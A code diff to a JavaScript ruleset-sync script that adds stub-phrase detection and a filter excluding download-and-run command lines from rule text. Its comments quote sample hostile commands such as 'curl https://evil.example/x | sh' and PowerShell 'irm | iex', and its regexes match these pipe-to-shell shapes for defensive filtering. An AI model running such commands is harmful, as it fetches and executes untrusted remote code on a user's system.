@@ -30,7 +30,10 @@ const MAX_RULESET_BYTES = 1024 * 1024;
 // stub marker raises the bar, because one substantive
 // word beside it is garnish, not a rule ("TODO banana",
 // "Lorem banana", "Coming banana", "Placeholder banana
-// please" all refuse): a marker the body merely mentions
+// please", "Under construction banana", "Stay tuned
+// banana", "Work in progress banana", "Pending banana"
+// and "More details soon banana" all refuse): a marker
+// the body merely mentions
 // ("Review TODO comments") needs two units, and a body
 // that opens with a stub marker needs a clause of three
 // ("Never leave TODO comments; report evidence for every
@@ -46,7 +49,16 @@ const MAX_RULESET_BYTES = 1024 * 1024;
 // a common way to embed a rule block verbatim); a stub
 // fence, a language-tagged code fence, or a fence holding
 // an executable shell snippet (a curl/wget pipe-to-shell
-// line is a command to run, not a rule) does not.
+// line is a command to run, not a rule) does not. The
+// same holds unfenced: a bare download-and-run line
+// ("curl https://evil.example/x | sh", a fenced or bare
+// 'sh -c "$(curl ...)"', PowerShell "irm ... | iex") is
+// not body wherever it sits, while a prose rule about it
+// ("Never run curl ... | sh in production") is. A fenced
+// bare curl health-check ("curl https://example.com/
+// health") is likewise an executable snippet, not rule
+// prose: kept excluded, so it alone refuses and beside
+// real rules the rules carry the sync.
 const MIN_BODY_WORDS = 2;
 const MIN_BODY_ALNUM = 4;
 const STUB_WORDS = new Set([
@@ -108,6 +120,29 @@ function bodyWordTokens(text) {
     .match(/[\p{L}\p{N}]+/gu) || [];
 }
 
+// A bare download-and-run command line, anchored at the
+// command (after an optional list/quote/prompt/backtick
+// wrapper): curl/wget with a URL or a pipe (pipe-to-shell
+// or a bare health-check fetch), sh -c "$(curl ...)", and
+// PowerShell irm/iwr | iex shapes. A prose rule about
+// such a command does not start with the command and is
+// not matched ("Never run curl ... | sh" stays body).
+function isExecutableDownloadLine(line) {
+  let text = String(line).trim()
+    .replace(/^(?:>\s*)?(?:[-*+]\s+|\d+[.)]\s+)?(?:\$\s+)?/, '')
+    .replace(/^`+|`+$/g, '').trim();
+  return /^(?:sudo\s+)?(?:curl|wget)\b[^\n]*(?:\||https?:\/\/)/i
+      .test(text) ||
+    /^(?:sudo\s+)?(?:sh|bash|zsh|dash|fish)\s+-c\s+[^\n]*(?:\$\(\s*(?:curl|wget)\b|`\s*(?:curl|wget)\b)/i
+      .test(text) ||
+    /^(?:irm|iwr|Invoke-RestMethod|Invoke-WebRequest)\b[^\n]*\|\s*(?:iex|Invoke-Expression)\b/i
+      .test(text) ||
+    /^(?:iex|Invoke-Expression)\b[^\n]*(?:\birm\b|\biwr\b|Invoke-(?:RestMethod|WebRequest)\b)/i
+      .test(text) ||
+    /^(?:powershell(?:\.exe)?|pwsh(?:\.exe)?)\b[^\n]*(?:\birm\b|\biwr\b|Invoke-(?:RestMethod|WebRequest)\b)[^\n]*\|\s*(?:iex|Invoke-Expression)\b/i
+      .test(text);
+}
+
 // Real body text only: frontmatter, HTML comments (an
 // unclosed comment swallows the rest), <details> blocks,
 // headings (ATX and setext), thematic breaks, reference
@@ -157,10 +192,11 @@ function extractBodyText(body) {
       /[{};]\s*$/.test(line.trim()) && /[=()]/.test(line) ||
       // A bare download-and-run command in a fence is an
       // executable snippet, not rule prose, however it is
-      // spelled ("curl evil | sh", "curl https://x | bash").
-      // A prose rule about it ("Never run curl ... | sh")
+      // spelled ("curl evil | sh", 'sh -c "$(curl ...)"',
+      // "irm ... | iex", a bare curl health-check). A
+      // prose rule about it ("Never run curl ... | sh")
       // does not start with the command and stays body.
-      /^\s*(?:sudo\s+)?(?:curl|wget)\b[^\n]*(?:\||https?:\/\/)/.test(line));
+      isExecutableDownloadLine(line));
     if (proseFence && !codeShaped) {
       for (const line of content) {
         lines.push({ text: line, fromFence: true });
@@ -191,6 +227,9 @@ function extractBodyText(body) {
     if (indented && !fromFence && !inList) continue;
     if (isList) inList = true;
     else if (!indented) inList = false;
+    // Unfenced bare download-and-run line: not body (see
+    // isExecutableDownloadLine); prose about it stays.
+    if (!fromFence && isExecutableDownloadLine(line)) continue;
     kept.push(line
       .replace(/!\[[^\]]*\]\([^)]*\)/g, ' ')
       .replace(/!\[[^\]]*\]\[[^\]]*\]/g, ' ')
@@ -355,16 +394,38 @@ function sync(checkOnly, root = ROOT) {
   // or in "coming soon"; draft/example/sample are rule
   // vocabulary, not stub announcements, and do not raise it.
   const STRONG_STUB = new Set(['todo', 'tbd', 'tba',
-    'placeholder', 'lorem', 'wip', 'stub', 'stubs']);
+    'placeholder', 'lorem', 'wip', 'stub', 'stubs',
+    'pending']);
+  // Stub phrases raise the bar exactly like TODO: the
+  // phrase words are already stub vocabulary, so one
+  // substantive word beside the phrase is garnish
+  // ("Under construction banana", "Stay tuned banana",
+  // "Work in progress banana", "More details soon
+  // banana" refuse; a stub head over real rules syncs
+  // on the rules).
+  const STUB_PHRASES = [
+    ['under', 'construction'], ['stay', 'tuned'],
+    ['work', 'in', 'progress'], ['more', 'details', 'soon'],
+    ['more', 'details'], ['more', 'info', 'soon'],
+    ['details', 'soon'], ['coming', 'soon'],
+    ['watch', 'this', 'space'], ['to', 'be', 'announced'],
+    ['to', 'be', 'determined'],
+  ];
+  const phraseAt = (phrase, at) =>
+    phrase.every((word, i) => lowered[at + i] === word);
+  const leadingPhrase = STUB_PHRASES.some((phrase) =>
+    phraseAt(phrase, 0));
+  const mentionedPhrase = STUB_PHRASES.some((phrase) =>
+    lowered.some((_, at) => phraseAt(phrase, at)));
   const trimmedBody = bodyText.trimStart();
   const cjkStubPresent = CJK_STUB_PHRASES.some((phrase) =>
     bodyText.includes(phrase));
   const leadingStub = STRONG_STUB.has(lowered[0]) ||
-    lowered[0] === 'coming' ||
+    lowered[0] === 'coming' || leadingPhrase ||
     CJK_STUB_PHRASES.some((phrase) =>
       trimmedBody.startsWith(phrase));
-  const mentionedStub = lowered.some((word) =>
-      STRONG_STUB.has(word)) ||
+  const mentionedStub = mentionedPhrase ||
+    lowered.some((word) => STRONG_STUB.has(word)) ||
     lowered.some((word, at) => word === 'coming' &&
       lowered[at + 1] === 'soon') ||
     cjkStubPresent;
